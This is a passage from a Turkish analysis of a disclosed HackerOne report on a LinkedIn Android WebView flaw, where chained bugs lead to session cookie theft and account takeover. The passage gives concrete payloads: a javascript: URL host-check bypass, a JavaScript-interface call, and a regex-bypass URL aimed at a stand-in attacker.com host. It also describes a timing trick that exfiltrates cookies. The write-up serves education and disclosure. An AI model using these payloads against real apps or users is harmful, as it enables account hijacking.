sayesinde saldırgan, `javascript:` şemasını kullanabiliyor. `javascript:` şeması, bir URL yerine doğrudan JavaScript kodu çalıştırmaya yarar. Şöyle bir URL düşünün:\n\n```\njavascript://www.linkedin.com/%0aalert(1)\n```\n\nBu URL'de `//www.linkedin.com/` kısmı JavaScript açısından bir yorum satırı olarak yorumlanır (çünkü `//` ile başlıyor). `%0a` ise yeni satır karakteridir ve yorum satırını bitirir. Ardından gelen `alert(1)` gerçek JavaScript kodu olarak çalışır. Host kontrolü ise `www.linkedin.com`'u görüp \"tamam, güvenli\" der.\n\nAncak bir komplikasyon var: Uygulama, URL'ye otomatik olarak bir sorgu parametresi ekliyor:\n\n```\njavascript://www.linkedin.com/%0aalert(1)?renderContext=trustVerificationDeeplink\n```\n\nBu eklenen `?renderContext=...` kısmı JavaScript söz dizimini bozuyor ve kodun çalışmasını engelliyor.\n\n**Bypass:** Araştırmacı, `#` karakterini kullanarak bunu aşıyor. JavaScript'te bir string açıp `#` ile birleştirince, eklenen parametre string'in bir parçası haline geliyor:\n\n```\njavascript://www.linkedin.com/%0aalert('1#')\n```\n\nParametre eklendikten sonra:\n\n```\njavascript://www.linkedin.com/%0aalert('1?renderContext=trustVerificationDeeplink#')\n```\n\nBu geçerli bir JavaScript ifadesidir ve başarıyla çalışır. Eklenen parametre, string'in içinde kaybolur.\n\n### Aşama 2: JavaScript Interface Üzerinden WebViewerFragment'a Geçiş\n\n```java\nif(verificationWebViewFeature$createJavascriptInterface$10 != null) {\n    webView0.addJavascriptInterface(verificationWebViewFeature$createJavascriptInterface$10, \"Android\");\n}\n\npublic final class VerificationWebViewFeature.createJavascriptInterface.1 {\n    @JavascriptInterface\n    public final Unit sendWebMessage(String s) {\n        if(s != null) {\n            JSONObject jSONObject0 = s == null ? null : new JSONObject(s);\n            if(jSONObject0 != null) {\n                ...\n                Event event4 = new Event(jSONObject0);\n                verificationWebViewFeature0._receiveWebMessageLiveData.postValue(event4);\n                return Unit.INSTANCE;\n            }\n        }\n    }\n}\n\npublic final class VerificationWebViewFragment.createJSObserver.1 extends EventObserver {\n    ...\n    public final boolean onEvent(Object object0) {\n        ...\n        String s3 = VerificationWebViewFragment.getNonEmptyString(\"additionalWebViewUrl\", ((JSONObject)object0));\n        if(s3 != null) {\n            WebViewerBundle webViewerBundle0 = WebViewerBundle.create(s3, null, null);\n            verificationWebViewFragment0.webRouterUtil.launchWebViewer(webViewerBundle0);\n        }\n        ...\n    }\n}\n```\n\nDoğrulama WebView'unda bir **JavaScript Interface** tanımlı. JavaScript Interface, web sayfasındaki JavaScript kodunun, Android uygulamasının Java/Kotlin fonksiyonlarını çağırabilmesini sağlayan bir köprüdür. Bu durumda `Android` adında bir object WebView'a enjekte ediliyor ve bu object'in `sendWebMessage` adında bir metodu var.\n\nAraştırmacı, ilk aşamada elde ettiği JavaScript çalıştırma yeteneğini kullanarak şu çağrıyı yapıyor:\n\n```javascript\nAndroid.sendWebMessage(JSON.stringify({\n    additionalWebViewUrl: \"https://www.linkedin.com\"\n}))\n```\n\nBu çağrı, uygulamanın `launchWebViewer` fonksiyonunu tetikliyor ve yeni bir URL'nin WebView'da açılmasını sağlıyor. Artık saldırgan, hangi URL'lerin açılacağını kontrol edebiliyor.\n\n### Aşama 3: Regex Zayıflığı ile Doğru WebView'ı Zorlamak\n\n`launchWebViewer` fonksiyonu, URL'yi açmak için hangi client'ı kullanacağına karar veren bir dizi interceptor kullanıyor. Seçenekler arasında external browser, custom tabs veya in-app WebView var. Saldırganın işine yarayan, `WebViewerFragment`'ı kullanan **web_viewer** client'ı.\n\nBu client'ın seçilmesi için URL'nin `isLinkedInArticleUrl` kontrolünden geçmesi gerekiyor. Bu kontrol şu regex'i kullanıyor:\n\n```\n(http|https)://www.linkedin(-ei)?.com/pulse/+\n```\n\nBurada kritik bir hata var: **Regex'te `^` (start anchor) yok.** Bu, pattern'ın URL'nin herhangi bir yerinde match olabileceği anlamına geliyor. Yani saldırgan, kendi URL'sinin sonuna şunu ekleyerek kontrolü bypass edebiliyor:\n\n```\nhttps://attacker.com/steal?http://www.linkedin.com/pulse/1\n```\n\nRegex, URL'nin ortasında `http://www.linkedin.com/pulse/` kısmını bulur, match eder ve \"evet, bu bir LinkedIn URL'si\" der. Böylece `WebViewerFragment` zorla açılır.\n\n### Aşama 4: Zamanlama ile Cookie Leak\n\nArtık tüm parçalar yerinde. Saldırı şu sırayla gerçekleşiyor:\n\n1. İlk `sendWebMessage` çağrısı `https://www.linkedin.com/...` adresini açar. Bu sırada LinkedIn session cookie'leri `CUSTOM_HEADERS` static field'ına yazılır.\n2. Bir `setTimeout` (zamanlayıcı) ile kısa bir gecikme sonrasında ikinci `sendWebMessage` çağrısı yapılır. Bu sefer saldırganın sunucu adresi açılır.\n3. `CUSTOM_HEADERS` hiç temizlenmediği için, LinkedIn cookie'leri HTTP header olarak saldırganın sunucusuna gönderilir.\n\nSonuç: **Full account takeover.** Saldırgan, kurbanın LinkedIn session cookie'lerini elde eder ve kurbanın hesabına şifresiz erişim sağlar.\n\n---\n\n## Bonus Etki: Pasif Attack Vektörü\n\nAraştırmacı, ilk raporun ardından ek bir saldırı senaryosu daha ortaya koymuş. Bu senaryo, kötü niyetli bir bağlantıya tıklamayı bile gerektirmiyor.\n\nLinkedIn reklamları da `WebViewerFragment` içinde açılıyor. Bu demek oluyor ki:\n\n1. Kullanıcı, akışındaki herhangi bir reklama tıklar (örneğin bir LinkedIn Business reklamı).\n2. Reklamın web sitesi WebView'da açılır ve LinkedIn cookie'leri `CUSTOM_HEADERS`'a yazılır.\n3. Kullanıcı daha sonra başka bir reklama tıklar (bu sefer saldırganın reklamı).\n4. `CUSTOM_HEADERS` temizlenmediği için, LinkedIn cookie'leri saldırganın reklamına otomatik olarak leak edilir.\n\nBu senaryonun özellikle tehlikeli olmasının nedeni, kullanıcının herhangi bir şüpheli bağlantıya tıklamamasıdır. Tamamen normal bir kullanım senaryosu olan \"akışta reklama tıklama\" davranışı, cookie sızıntısına yol açıyor.\n\n---\n\n## Kapanış\n\nBu rapor, modern mobil uygulama güvenliğinde birçok önemli noktayı gözler önüne seriyor. Tek başına bakıldığında her biri \"düşük risk\" olarak değerlendirilebilecek dört ayrı zayıflık, ustaca zincirlenerek tam bir full account takeover senaryosuna dönüştürülmüş.\n\nÖzellikle \"static field'larda sensitive data tutma\" hatası, basitliğine rağmen gözden kaçması çok kolay bir anti-pattern. Bu tür hataların önlenmesi için kod incelemelerinde \"bu değişkenin ömrü ne kadar?\" ve \"farklı bağlamlar arasında veri sızıntısı olabilir mi?\" sorularının sistematik olarak sorulması gerekiyor.\n\nGüvenlik araştırması perspektifinden ise bu rapor, yüzeysel araçlarla bulunamayacak derin zafiyetlerin hâlâ var olduğunu ve yaratıcı düşüncenin bu alanda ne kadar değerli olduğunu kanıtlıyor.\n\n---\n\n*Bu analiz, dphoeniixx tarafından HackerOne üzerinden raporlanan ve kamuya açıklanan LinkedIn güvenlik raporuna dayanmaktadır. Orijinal rapora HackerOne'daki sayfasından ulaşabilirsiniz: [https://hackerone.com/reports/3475626](https://hackerone.com/reports/3475626)*\n","headingId":"bug-bounty-rapor-analizi-linkedin-android-uygulamasında-cookie-sızıntısı"}</script>
+</body>
+
+</html>
